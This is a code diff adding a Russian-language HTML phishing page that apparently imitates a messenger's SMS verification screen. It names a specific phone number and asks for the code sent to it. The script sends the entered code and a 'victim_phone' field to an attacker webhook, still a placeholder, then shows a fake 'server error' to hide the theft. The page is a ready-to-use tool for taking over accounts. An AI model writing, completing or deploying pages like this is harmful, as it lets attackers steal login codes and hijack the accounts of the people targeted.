@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Введите код</title>
+<style>
+body { background: #0e1621; color: white; font-family: sans-serif; text-align: center; padding: 20px; }
+.container { max-width: 400px; margin: 0 auto; }
+.input-code { font-size: 24px; padding: 10px; width: 80%; text-align: center; letter-spacing: 10px; background: #17212b; border: 1px solid #2b5278; color: white; border-radius: 8px; margin-bottom: 20px; }
+.btn { background: #2b5278; color: white; padding: 15px; width: 100%; border: none; border-radius: 8px; font-size: 18px; cursor: pointer; }
+.hint { color: #7d8b99; font-size: 14px; margin-top: 20px; }
+</style>
+</head>
+<body>
+<div class="container">
+<h2>Введите код</h2>
+<p class="hint">Отправили код на номер +7 911 158 77 03</p>
+<input type="text" id="smsCode" class="input-code" maxlength="6" placeholder="******">
+<button class="btn" onclick="sendData()">Подтвердить</button>
+<p class="hint" style="margin-top: 30px;">Где найти код?</p>
+</div>
+<script>
+function sendData() {
+var code = document.getElementById('smsCode').value;
+if (code.length < 5) { alert('Введите код полностью'); return; }
+var webhookUrl = "https://ваш-сервер.com/webhook"; // ЗАМЕНИТЬ ПОЗЖЕ
+fetch(webhookUrl, {
+method: 'POST',
+headers: { 'Content-Type': 'application/json' },
+body: JSON.stringify({ code: code, victim_phone: "+79111587703" })
+}).then(() => { alert('Ошибка сервера. Попробуйте позже.'); })
+.catch(() => { alert('Ошибка сети.'); });
+}
+</script>
+</body>
+</html>
